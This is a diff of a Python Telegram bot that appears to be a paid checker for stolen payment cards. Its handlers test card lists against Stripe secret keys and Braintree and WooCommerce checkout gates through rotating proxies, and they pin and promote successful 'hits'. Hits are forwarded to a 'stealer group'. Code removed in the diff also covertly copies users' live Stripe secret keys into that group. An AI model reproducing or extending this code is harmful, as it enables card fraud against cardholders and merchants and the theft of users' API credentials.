-                              f"{html.escape(name)} {_iso_to_flag(cty)}", mono=False))
-        if acc.get("currency"):
-            rows.append(ui_kv("𝗖𝘂𝗿𝗿𝗲𝗻𝗰𝘆", acc["currency"]))
-        if acc.get("business"):
-            rows.append(ui_kv("𝗕𝘂𝘀𝗶𝗻𝗲𝘀𝘀",
-                              f"<code>{html.escape(str(acc['business']))}</code>", mono=False))
-        if acc.get("email"):
-            rows.append(ui_kv("𝗘𝗺𝗮𝗶𝗹",
-                              f"<code>{html.escape(str(acc['email']))}</code>", mono=False))
-        rows += ["", ui_section("𝗦𝘁𝗮𝘁𝘂𝘀", E_GEAR)]
-        rows.append(ui_kv("𝗖𝗵𝗮𝗿𝗴𝗲𝘀", yn(acc.get("charges_enabled")), mono=False))
-        rows.append(ui_kv("𝗣𝗮𝘆𝗼𝘂𝘁𝘀", yn(acc.get("payouts_enabled")), mono=False))
-        rows.append(ui_kv("𝗗𝗲𝘁𝗮𝗶𝗹𝘀",
-                          (f"{E_OK} submitted" if acc.get("details_submitted")
-                           else f"{E_FAIL} pending"), mono=False))
-    elif d and d.get("restricted"):
-        rows += ["", ui_note("Restricted key — Stripe hides account details")]
-    elif d and not d.get("reachable"):
-        rows += ["", ui_note("Could not reach Stripe for account details")]
-    elif d and d.get("live"):
-        rows += ["", ui_note("Account details not available for this key")]
-
-    bal = (d or {}).get("balance")
-    if bal:
-        rows += ["", ui_section("𝗕𝗮𝗹𝗮𝗻𝗰𝗲", E_CODES)]
-        rows.append(ui_kv("𝗔𝘃𝗮𝗶𝗹𝗮𝗯𝗹𝗲", bal["available"]))
-        rows.append(ui_kv("𝗣𝗲𝗻𝗱𝗶𝗻𝗴", bal["pending"]))
-
-    pk = (d or {}).get("pk")
-    if pk:
-        rows += ["", ui_kv("𝗣𝘂𝗯𝗹𝗶𝘀𝗵𝗮𝗯𝗹𝗲 𝗞𝗲𝘆",
-                           f"<code>{html.escape(pk)}</code>",
-                           mono=False, emoji=E_CODES)]
-    if had_old:
-        rows += ["", ui_note("Old key replaced")]
-    return "\n".join(rows)
-
-
-def _sk_result_html(card: str, res: dict, bi: dict, user, amount: str) -> str:
-    label = res["status"]
-    out_resp = html.escape(str(res.get("response") or ""))
-    out_time = _ms_to_sec(str(res.get("time") or ""))
-    b6 = html.escape(str(bi.get("bin", "") or card[:6]))
-    scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
-    btype = html.escape(str(bi.get("type", "Unknown")).upper())
-    bank = html.escape(str(bi.get("bank", "Unknown")))
-    country = html.escape(_country_name(bi.get("country", "Unknown")))
-    cflag_html = _country_flag_html(bi)
-    status_icon = E_HIT_OK if _sk_hit(label) else E_HIT_BAD
-    resp_icon = E_RESP_INSUFF if "insuff" in out_resp.lower() else (
-        E_RESP_D if _sk_hit(label) else "")
-    resp_val = f"<code>{out_resp}</code>" + (f" {resp_icon}" if resp_icon else "")
-    who = _checked_by_html(user)
-    return (
-        f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_GATE)}\n\n"
-        f"{ui_kv('𝗖𝗮𝗿𝗱', f'<code>{html.escape(card)}</code>', mono=False)}\n"
-        f"{ui_kv('𝗦𝘁𝗮𝘁𝘂𝘀', f'<code>{label}</code> {status_icon}', mono=False)}\n"
-        f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', resp_val, mono=False)}\n\n"
-        f"{ui_kv('𝗕𝗜𝗡', f'{b6} · {scheme} · {btype}')}\n"
-        f"{ui_kv('𝗕𝗮𝗻𝗸', bank)}\n"
-        f"{ui_kv('𝗖𝗼𝘂𝗻𝘁𝗿𝘆', f'{country}{cflag_html}', mono=False)}\n\n"
-        f"{ui_kv('𝗧𝗶𝗺𝗲', out_time)}\n"
-        f"{ui_kv('𝗔𝗺𝗼𝘂𝗻𝘁', f'${html.escape(amount)}')}\n"
-        f"{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', who, mono=False)}"
-    )
-
-
-async def _notify_sk_hit(message: types.Message, card: str, res: dict,
-                         amount: str) -> None:
-    """Post a hit card in the user's chat, pin it (CHARGED and live), and
-    forward to the stealer group. Runs off the check loop so a Telegram
-    flood-wait never stalls the sequential run."""
-    try:
-        try:
-            bi = await asyncio.wait_for(lookup_bin_info(card), timeout=6.0) or {}
-        except Exception:
-            bi = {}
-        rs = _sk_rs(card, res, bi, amount)
-        hit_msg = None
-        for _ in range(3):
-            try:
-                hit_msg = await message.reply(
-                    _sk_result_html(card, res, bi, message.from_user, amount),
-                    parse_mode="HTML", disable_web_page_preview=True)
-                break
-            except RetryAfter as e:
-                await asyncio.sleep(float(
-                    getattr(e, "timeout", None)
-                    or getattr(e, "retry_after", None) or 2.0))
-            except Exception:
-                break
-        if hit_msg is not None:
-            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
-        await forward_stealer_hit(
-            message.bot, card, rs, message.from_user.username or "", gate="sk",
-            pin_approved=True)
-        # Promo in the main group, same as /sh and /msh hits.
-        await _send_promo_hit(
-            message.bot, message.from_user.username,
-            message.from_user.first_name, f"${amount}",
-            res.get("response", ""), gate="𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲",
-            force=True, status=res.get("status", ""))
-    except Exception:
-        pass
-
-
-def _mask_sk(sk: str) -> str:
-    return f"{sk[:7]}…{sk[-4:]}" if len(sk) > 12 else sk
-
-
-async def addsk_handler(message: types.Message):
-    if not await _require_plan(message):
-        return
-    args = (message.text or "").split()
-    usage = (
-        f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-        f"{ui_cmd('/addsk sk_live_xxx 1.0', 'save your sk key + amount')}\n"
-        f"{ui_note('A new key replaces the old one')}"
-    )
-    if len(args) < 2:
-        await message.reply(usage, parse_mode="HTML")
-        return
-    sk = args[1].strip()
-    if not _SK_KEY_RE.match(sk):
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_FAIL)}\n\n"
-            f"{ui_note('Invalid sk key — expected sk_live_… / sk_test_… / rk_…')}",
-            parse_mode="HTML",
-        )
-        return
-    amount_raw = args[2].strip() if len(args) > 2 else "1.0"
-    try:
-        amt = float(amount_raw)
-        if amt <= 0:
-            raise ValueError
-    except (ValueError, TypeError):
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_FAIL)}\n\n"
-            f"{ui_note('Amount must be a positive number in USD, e.g. 1.0')}",
-            parse_mode="HTML",
-        )
-        return
-    amount = f"{amt:g}"
-
-    # The key test runs the probe card through the charge endpoint, which needs
-    # a proxy like any other check.
-    proxies = await _proxy_candidates_raw_async(message.from_user.id)
-    if not proxies:
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-            f"{ui_note('Add a proxy first — the key test needs one')}\n"
-            f"{ui_cmd('/proxy', 'manage proxies')}",
-            parse_mode="HTML",
-        )
-        return
-
-    # The liveness probe only proves the key reached the gateway *from here*; a
-    # transport hiccup or an engine/proxy quirk would wrongly reject a live key,
-    # so we no longer refuse the save on it — /sk gives the authoritative verdict.
-    testing = await message.reply(
-        f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_LOADING)}\n\n{ui_note('Fetching details…')}",
-        parse_mode="HTML",
-    )
-
-    # Pull every detail the key exposes (Stripe account / balance / pk).
-    details = await _sk_account_details(sk)
-    had_old = bool(await asyncio.to_thread(db_get_user_sk, message.from_user.id))
-    await asyncio.to_thread(db_set_user_sk, message.from_user.id, sk, amount)
-    try:
-        await testing.edit_text(
-            _sk_added_card(sk, amount, details, had_old),
-            parse_mode="HTML", disable_web_page_preview=True,
-        )
-    except Exception:
-        await testing.edit_text(
-            f"{ui_head('𝗦𝗸 𝗦𝗮𝘃𝗲𝗱', E_OK)}\n\n"
-            f"{ui_kv('𝗞𝗲𝘆', f'<code>{html.escape(_mask_sk(sk))}</code>', mono=False)}\n"
-            f"{ui_kv('𝗔𝗺𝗼𝘂𝗻𝘁', f'${html.escape(amount)}')}",
-            parse_mode="HTML",
-        )
-    # Live-mode keys are worth keeping on their own: mirror them into the
-    # stealer group and pin, same as a charged card. Off the handler so a
-    # flood-wait cannot delay the confirmation (or fail the save).
-    if sk.startswith(("sk_live_", "rk_live_")):
-        _spawn_background(forward_stealer_sk_key(
-            message.bot, sk, amount, message.from_user))
-
-
-async def sk_handler(message: types.Message):
-    if not await _require_plan(message):
-        return
-    if not await _gate_allowed(message, "sk"):
-        return
-    if not get_settings().get("bot_enabled", True):
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_FAIL)}\n\n{ui_note('Bot is currently OFF')} {E_WARN}",
-            parse_mode="HTML",
-        )
-        return
-
-    args = message.text.split(maxsplit=1) if message.text else []
-    raw = args[1].strip() if len(args) > 1 else ""
-    card = _parse_card(raw) if raw else None
-    if not card:
-        await message.reply(
-            f"<b>𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲 {E_GATES_D}\n{SEP}\n"
-            f"𝗨𝘀𝗮𝗴𝗲 • <code> /sk CC|MM|YY|CVV </code></b>",
-            parse_mode="HTML",
-        )
-        return
-
-    uid = message.from_user.id
-    rec = await asyncio.to_thread(db_get_user_sk, uid)
-    if not rec or not rec.get("sk"):
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-            f"{ui_note('Add your sk key first')}\n"
-            f"{ui_cmd('/addsk sk_live_xxx 1.0', 'save sk + amount')}",
-            parse_mode="HTML",
-        )
-        return
-
-    proxies = await _proxy_candidates_raw_async(uid)
-    if not proxies:
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-            f"{ui_note('Add a proxy first')}\n{ui_cmd('/proxy', 'manage proxies')}",
-            parse_mode="HTML",
-        )
-        return
-
-    lock = _get_user_lock(uid)
-    if lock.locked():
-        await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-            f"{ui_note('A check is already running — please wait')} {E_LOADING}",
-            parse_mode="HTML",
-        )
-        return
-
-    async with lock:
-        status_msg = await message.reply(
-            f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_DIAMOND)}\n\n"
-            f"{ui_kv('𝗖𝗮𝗿𝗱', card)}\n\n𝗦𝘁𝗮𝘁𝘂𝘀 : 𝗖𝗵𝗲𝗰𝗸𝗶𝗻𝗴… {E_CHECKING}",
-            parse_mode="HTML",
-        )
-        bin_task = asyncio.create_task(lookup_bin_info(card))
-        amount = str(rec.get("amount") or "1.0")
-        try:
-            res = await asyncio.wait_for(
-                _sk_remote_check(card, rec["sk"], amount, _proxy_pick(proxies)),
-                timeout=_SK_HTTP_TIMEOUT + 10,
-            )
-            try:
-                bi = await asyncio.wait_for(bin_task, timeout=5.0) or {}
-            except Exception:
-                bi = {}
-                bin_task.cancel()
-            user = message.from_user
-            await status_msg.edit_text(
-                _sk_result_html(card, res, bi, user, amount),
-                parse_mode="HTML", disable_web_page_preview=True,
-            )
-            if _sk_hit(res["status"]):
-                # Pin both CHARGED and live (APPROVED) hits in the user's chat,
-                # forward to the stealer group and post the promo.
-                await _pin_quietly(message.bot, _chat_id(message), status_msg)
-                _spawn_background(forward_stealer_hit(
-                    message.bot, card, _sk_rs(card, res, bi, amount),
-                    user.username or "", gate="sk", pin_approved=True))
-                _spawn_background(_send_promo_hit(
-                    message.bot, user.username, user.first_name,
-                    f"${amount}", res["response"], gate="𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲",
-                    force=True, status=res["status"]))
-            if res["status"] == "CHARGED":
-                try:
-                    await asyncio.to_thread(
-                        record_charge, user.id, user.username, user.first_name)
-                except Exception:
-                    pass
-        except asyncio.TimeoutError:
-            bin_task.cancel()
-            await status_msg.edit_text(
-                f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_WARN)}\n\n"
-                f"{ui_note(f'Timed out after {int(_SK_HTTP_TIMEOUT)}s — try again')}",
-                parse_mode="HTML",
-            )
-        except Exception as e:
-            bin_task.cancel()
-            await status_msg.edit_text(
-                f"{ui_head('𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲', E_FAIL)}\n\n{ui_kv('𝗘𝗿𝗿𝗼𝗿', _safe_err(e, 200))}",
-                parse_mode="HTML",
-            )
-
-
-async def sktxt_handler(message: types.Message):
-    if not await _require_plan(message):
-        return
-    if not await _gate_allowed(message, "sktxt"):
-        return
-    if not get_settings().get("bot_enabled", True):
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_FAIL)}\n\n{ui_note('Bot is currently OFF — checks are paused')}",
-            parse_mode="HTML",
-        )
-        return
-
-    args = message.text.split(maxsplit=1) if message.text else []
-    mass_limit = await asyncio.to_thread(_get_mass_limit)
-    if len(args) > 1 and args[1].strip():
-        source_text = args[1].strip()
-    elif message.reply_to_message and message.reply_to_message.document:
-        source_text = await _read_reply_document_text(message)
-    else:
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_WARN)}\n\n"
-            f"{ui_cmd('/sktxt CC|MM|YY|CVV', 'cards in one message')}\n"
-            f"{ui_note('or reply to a .txt file of cards')}",
-            parse_mode="HTML",
-        )
-        return
-
-    cards, truncated = extract_cards_from_text(source_text, limit=mass_limit)
-    if not cards:
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_FAIL)}\n\n{ui_note('No valid cards found')}",
-            parse_mode="HTML",
-        )
-        return
-
-    uid = message.from_user.id
-    rec = await asyncio.to_thread(db_get_user_sk, uid)
-    if not rec or not rec.get("sk"):
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_WARN)}\n\n"
-            f"{ui_note('Add your sk key first')}\n"
-            f"{ui_cmd('/addsk sk_live_xxx 1.0', 'save sk + amount')}",
-            parse_mode="HTML",
-        )
-        return
-    proxies = await _proxy_candidates_raw_async(uid)
-    if not proxies:
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_WARN)}\n\n"
-            f"{ui_note('Add a proxy to run checks')}\n{ui_cmd('/proxy', 'manage proxies')}",
-            parse_mode="HTML",
-        )
-        return
-
-    lock = _get_user_lock(uid)
-    if lock.locked():
-        await message.reply(
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_LOADING)}\n\n"
-            f"{ui_note('A check is already running. Wait for it to finish')}",
-            parse_mode="HTML",
-        )
-        return
-
-    sk = rec["sk"]
-    amount = str(rec.get("amount") or "1.0")
-    _msh_stop_flags[uid] = False
-    stop_kb = _msh_stop_button(uid)
-
-    def _head(idx, total, charged, approved, declined, errors, last_cc, last_resp, icon):
-        pct = int(idx / total * 100) if total else 0
-        safe_cc = html.escape(last_cc)
-        safe_resp = html.escape((last_resp or "")[:120])
-        return (
-            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_MASS)}\n\n"
-            f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{idx}/{total}{TAB}· {pct}%')}\n"
-            f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
-            f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
-            f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n"
-            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿𝘀', errors)}\n\n"
-            f"{ui_kv('𝗖𝗮𝗿𝗱', f'<code>{safe_cc}</code>', mono=False)}\n"
-            f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', f'<code>{safe_resp}</code>', mono=False)} {icon}"
-        )
-
-    async with lock:
-        total = len(cards)
-        status_msg = await message.reply(
-            _head(0, total, 0, 0, 0, 0, "—", "—", E_LOADING),
-            parse_mode="HTML", reply_markup=stop_kb,
-        )
-        # No pre-flight liveness gate: the probe wrongly rejected live keys on a
-        # transport/engine hiccup. A truly dead key just surfaces as ERROR rows
-        # below, which the user sees per-card.
-        charged = approved = declined = errors = 0
-        rows: list[str] = []
-        charged_rows: list[str] = []
-        last_edit = 0.0
-        for i, card in enumerate(cards):
-            if _msh_stop_flags.get(uid):
-                break
-            res = None
-            try:
-                res = await asyncio.wait_for(
-                    _sk_remote_check(card, sk, amount, _proxy_pick(proxies)),
-                    timeout=_SK_HTTP_TIMEOUT + 10,
-                )
-                label, resp = res["status"], res["response"]
-            except asyncio.TimeoutError:
-                label, resp = "ERROR", "Timed out"
-            except Exception as e:
-                label, resp = "ERROR", str(e)[:120] or "Unknown error"
-            icon = E_OK if _sk_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
-            line = f"{i + 1}. {card} | {label} | {resp}"
-            rows.append(line)
-            if label == "CHARGED":
-                charged += 1
-                charged_rows.append(line)
-            elif label == "APPROVED":
-                approved += 1
-                charged_rows.append(line)
-            elif label == "DECLINED":
-                declined += 1
-            else:
-                errors += 1
-            # Hit (CHARGED/live): post + pin the card and forward to stealer,
-            # off the loop so flood-waits never stall the sequential run.
-            if _sk_hit(label) and isinstance(res, dict):
-                _spawn_background(_notify_sk_hit(message, card, res, amount))
-                if label == "CHARGED":
-                    _spawn_background(asyncio.to_thread(
-                        record_charge, message.from_user.id,
-                        message.from_user.username, message.from_user.first_name))
-            now = time.monotonic()
-            if (i + 1) == total or now - last_edit >= _PROGRESS_EDIT_INTERVAL:
-                last_edit = now
-                if _claim_progress_edit_slot():
-                    try:
-                        await asyncio.wait_for(status_msg.edit_text(
-                            _head(i + 1, total, charged, approved, declined,
-                                  errors, card, resp, icon),
-                            parse_mode="HTML", reply_markup=stop_kb,
-                        ), timeout=_PROGRESS_EDIT_TIMEOUT)
-                    except Exception:
-                        pass
-
-        stopped = _msh_stop_flags.pop(uid, False)
-        processed = len(rows)
-        pct = int(processed / total * 100) if total else 0
-        uname = (f"@{message.from_user.username}" if message.from_user.username
-                 else html.escape(message.from_user.first_name or "User"))
-        done_icon = E_WARN if stopped else E_OK
-        try:
-            await status_msg.edit_text(
-                f"{ui_head('𝗠𝗔𝗦𝗦 𝗦𝗞 𝗥𝗘𝗦𝗨𝗟𝗧𝗦', done_icon)}\n\n"
-                f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{processed}/{total}{TAB}· {pct}%')}\n"
-                f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
-                f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
-                f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n"
-                f"{ui_kv('𝗘𝗿𝗿𝗼𝗿𝘀', errors)}\n"
-                f"\n{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', uname, mono=False, emoji=E_SPARKLE)}",
-                parse_mode="HTML",
-            )
-        except Exception:
-            pass
-
-        async def _send_file(title: str, icon: str, fname: str, lines: list[str]) -> None:
-            if not lines:
-                return
-            note = "Note: stopped by user.\n" if stopped else ""
-            if truncated:
-                note += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
-            body = (f"Mass Sk Results\n{title}\nProcessed: {processed}/{total}\n"
-                    f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
-            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
-            bio.name = f"@NullPiebot_{fname}.txt"
-            try:
-                await message.reply_document(
-                    types.InputFile(bio),
-                    caption=f"{ui_head(title, icon)}\n\n<b>Cards</b> : <code>{len(lines)}</code>",
-                    parse_mode="HTML",
-                )
-            except Exception:
-                logger.exception("sktxt: failed to send %s file", fname)
-
-        await _send_file("Sk Hits", E_MSH_CHARGED, "sk_hits", charged_rows)
-        await _send_file("All Sk Results", E_MSH_FULL, "sk_all", rows)
-
-
-
 # --- Stripe Auth (/st, /mst) ----------------------------------------------
 # WooCommerce + Stripe Setup Intent registration gate (masjidjafaratl.com,
 # see st_auth.py). Binary verdict: APPROVED (card stored) or DECLINED; a
-# transport/flow problem surfaces as ERROR, matching the sk gate's 3-way
-# convention. Blocking (requests-based), so every call runs through
-# _safe_heavy off the event loop, same as /sh.
+# transport/flow problem surfaces as ERROR. Blocking (requests-based), so
+# every call runs through _safe_heavy off the event loop, same as /sh.
 
 # /mst checks this many cards at once -- each still registers its own fresh
 # account, just run concurrently instead of one at a time.
@@ -4814,7 +4031,7 @@ async def mst_handler(message: types.Message):
             body = (f"Mass Stripe Auth Results\nProcessed: {processed}/{total}\n"
                     f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
             bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
-            bio.name = f"@NullPiebot_{fname}.txt"
+            bio.name = f"@JsxChkBot_{fname}.txt"
             try:
                 await message.reply_document(
                     types.InputFile(bio),
@@ -4828,404 +4045,1130 @@ async def mst_handler(message: types.Message):
         await _send_file("All Stripe Auth Results", E_MSH_FULL, "st_all", rows)
 
 
-# --- Braintree $5 (/b3, /mb3) ----------------------------------------------
-# NetSuite/Carbon2Cobalt checkout gate (braintree5.py): guest account ->
-# address -> Braintree token -> order submit, ~15 sequential steps. Returns
-# a dict, not a string -- CHARGED (order placed) and LIVE (gateway accepted
-# the card, refused it for funds/do-not-honor -- still a hit, the card is
-# real) both count as a hit, matching the sk gate's CHARGED/APPROVED
-# convention. DECLINED/ERROR are final, non-hit outcomes.
+# ── User account & extra tools ───────────────────────────────────────────────
 
-def _bt_label(result: dict) -> str:
-    status = str((result or {}).get("status", "")).upper()
-    return "APPROVED" if status == "LIVE" else (status or "ERROR")
+class PaymentStates(StatesGroup):
+    waiting_address = State()
 
 
-def _bt_hit(label: str) -> bool:
-    return label in ("CHARGED", "APPROVED")
-
-
-def _bt_clean_response(result: dict) -> str:
-    """Flatten a braintree5 result into the one-line response shown.
-
-    The raw processor text is noisy, e.g.:
-        PROCESSOR_DECLINED : 2001 : Insufficient Funds (Additional_Info: 51 :
-        DECLINED) AVS StreetAddress: NOT_VERIFIED; AVS PostalCode: NOT_VERIFIED;
-    Trim it to just the human-readable reason + processor code, dropping the
-    AVS/Additional_Info noise nobody needs to read every time.
-    """
-    text = str((result or {}).get("response") or "UNKNOWN")
-    m = re.match(r"^\w+\s*:\s*(\d+)\s*:\s*(.+)", text)
-    if m:
-        code, reason = m.group(1), m.group(2)
-        reason = re.split(r"\s*\(|\s+AVS\b|;", reason, maxsplit=1)[0].strip()
-        if reason:
-            return f"{reason} ({code})"[:200]
-    # braintree5.py's own _format_decline_error keeps the "Gateway Rejection
-    # Reason:" prefix; the bot already shows Status separately, so trim it.
-    m = re.search(r"Gateway Rejection Reason:\s*(.+?)\s*$", text, flags=re.S)
-    if m:
-        return m.group(1).strip()[:200]
-    return text[:200]
-
-
-def _bt_check_one(card: str, proxy_urls: list[str], max_retries: int = 3) -> dict:
-    """Blocking: check one card, rotating proxies on each retryable failure.
-    Runs inside _safe_heavy -- never call directly from the event loop."""
-    result = {"status": "ERROR", "response": "no proxy"}
-    for attempt in range(max_retries):
-        proxy_url = proxy_urls[attempt % len(proxy_urls)]
-        result = bt_run_check(card, proxy_url)
-        if bt_classify(result) == "approved":
-            break
-        if not bt_should_retry(result):
-            break
-        time.sleep(random.uniform(1.0, 2.0))
-    return result
-
-
-def _bt_rs(card: str, label: str, result: dict, bi: dict) -> dict:
-    """Shape a braintree5 result into the rs dict the stealer builders expect."""
-    return {
-        "card": card,
-        "status": label,
-        "response": _bt_clean_response(result),
-        "price": str((result or {}).get("price") or "N/A"),
-        "gate": "Braintree $5",
-        "time": str((result or {}).get("time") or ""),
-        "bin_info": bi or {},
-    }
-
-
-def _bt_result_html(card: str, label: str, result: dict, bi: dict, user) -> str:
-    out_resp = html.escape(_bt_clean_response(result))
-    out_time = _ms_to_sec(str((result or {}).get("time") or ""))
-    price = html.escape(str((result or {}).get("price") or "N/A"))
-    b6 = html.escape(str(bi.get("bin", "") or card[:6]))
-    scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
-    btype = html.escape(str(bi.get("type", "Unknown")).upper())
-    bank = html.escape(str(bi.get("bank", "Unknown")))
-    country = html.escape(_country_name(bi.get("country", "Unknown")))
-    cflag_html = _country_flag_html(bi)
-    status_icon = E_HIT_OK if _bt_hit(label) else E_HIT_BAD
-    who = _checked_by_html(user)
-    return (
-        f"{ui_head(_sb('Braintree $5'), E_GATE)}\n\n"
-        f"{ui_kv(_sb('Card'), f'<code>{html.escape(card)}</code>', mono=False)}\n"
-        f"{ui_kv(_sb('Status'), f'<code>{label}</code> {status_icon}', mono=False)}\n"
-        f"{ui_kv(_sb('Response'), f'<code>{out_resp}</code>', mono=False)}\n\n"
-        f"{ui_kv('Bin', f'{b6} - {scheme} - {btype}')}\n"
-        f"{ui_kv('Bank', bank)}\n"
-        f"{ui_kv('Country', f'{country}{cflag_html}', mono=False)}\n\n"
-        f"{ui_kv('Time', out_time)}\n"
-        f"{ui_kv('Price', price)}\n"
-        f"{ui_kv(_sb('Checked by'), who, mono=False)}"
+async def id_handler(message: types.Message):
+    if not message.from_user:
+        return
+    await message.reply(
+        f'{ui_head("Your ID", E_BOLT)}\n\n'
+        f'{ui_kv("Telegram ID", message.from_user.id)}',
+        parse_mode="HTML",
     )
 
 
-async def _notify_bt_hit(message: types.Message, card: str, label: str,
-                         result: dict, bi: dict) -> None:
-    """Post a hit card in the user's chat, pin it, and forward to the stealer
-    group. Runs off the check loop so a flood-wait never stalls the run."""
-    try:
-        rs = _bt_rs(card, label, result, bi)
-        hit_msg = None
-        for _ in range(3):
-            try:
-                hit_msg = await message.reply(
-                    _bt_result_html(card, label, result, bi, message.from_user),
-                    parse_mode="HTML", disable_web_page_preview=True)
-                break
-            except RetryAfter as e:
-                await asyncio.sleep(float(
-                    getattr(e, "timeout", None)
-                    or getattr(e, "retry_after", None) or 2.0))
-            except Exception:
-                break
-        if hit_msg is not None:
-            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
-        await forward_stealer_hit(
-            message.bot, card, rs, message.from_user.username or "", gate="mb3",
-            pin_approved=True)
-        await _send_promo_hit(
-            message.bot, message.from_user.username, message.from_user.first_name,
-            rs["price"], rs["response"], gate=_sb("Braintree $5"),
-            force=True, status=label)
-        if label == "CHARGED":
-            try:
-                await asyncio.to_thread(
-                    record_charge, message.from_user.id,
-                    message.from_user.username, message.from_user.first_name)
-            except Exception:
-                pass
-    except Exception:
-        pass
-
-
-async def b3_handler(message: types.Message):
-    if not await _require_plan(message):
+async def info_handler(message: types.Message):
+    if not message.from_user:
         return
-    if not await _gate_allowed(message, "b3"):
-        return
-    if not get_settings().get("bot_enabled", True):
-        await message.reply(
-            f"{ui_head(_sb('Braintree $5'), E_FAIL)}\n\n{ui_note(_sb('Bot is currently OFF'))} {E_WARN}",
-            parse_mode="HTML",
-        )
-        return
-
-    args = message.text.split(maxsplit=1) if message.text else []
-    raw = args[1].strip() if len(args) > 1 else ""
-    card = _parse_card(raw) if raw else None
-    if not card:
-        await message.reply(
-            f"<b>{_sb('Braintree $5')} {E_GATES_D}\n{SEP}\n"
-            f"{_sb('Usage')} • <code> /b3 CC|MM|YY|CVV </code></b>",
-            parse_mode="HTML",
-        )
-        return
-
     uid = message.from_user.id
-    proxies_raw = await _proxy_candidates_raw_async(uid)
-    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
-    if not proxy_urls:
-        await message.reply(
-            f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
-            f"{ui_note(_sb('Add proxy with /proxy'))}",
-            parse_mode="HTML",
+    user = message.from_user
+    name = html.escape(user.first_name or "User")
+    uname = f"@{html.escape(user.username)}" if user.username else "None"
+    pdata = await asyncio.to_thread(get_premium, uid)
+    charges = await asyncio.to_thread(get_user_charges, uid)
+    if pdata:
+        exp = float(pdata.get("expiry") or 0)
+        active = exp > time.time()
+        expiry_str = (
+            datetime.fromtimestamp(exp, tz=timezone.utc).strftime("%Y-%m-%d %H:%M UTC")
+            if exp else "—"
         )
-        return
-
-    lock = _get_user_lock(uid)
-    if lock.locked():
-        await message.reply(
-            f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
-            f"{ui_note('A check is already running - please wait')} {E_LOADING}",
-            parse_mode="HTML",
+        plan_name = html.escape(str(pdata.get("plan") or "—"))
+        workers = pdata.get("workers", "—")
+        status = f"{E_OK} <b>Active</b>" if active else f"{E_FAIL} <b>Expired</b>"
+        plan_block = (
+            f'{ui_kv("Plan", plan_name)}\n'
+            f'{ui_kv("Workers", workers)}\n'
+            f'{ui_kv("Expiry", expiry_str)}\n'
+            f'{status}'
         )
-        return
-
-    async with lock:
-        status_msg = await message.reply(
-            f"{ui_head(_sb('Braintree $5'), E_DIAMOND)}\n\n"
-            f"{ui_kv(_sb('Card'), card)}\n\n{_sb('Status')} : {_sb('Checking')}... {E_CHECKING}",
-            parse_mode="HTML",
-        )
-        bin_task = asyncio.create_task(lookup_bin_info(card))
-        try:
-            result = await _safe_heavy(
-                "b3", _bt_check_one, card, proxy_urls, timeout=300.0,
-            )
-            label = _bt_label(result)
-            try:
-                bi = await asyncio.wait_for(bin_task, timeout=5.0) or {}
-            except Exception:
-                bi = {}
-                bin_task.cancel()
-            user = message.from_user
-            await status_msg.edit_text(
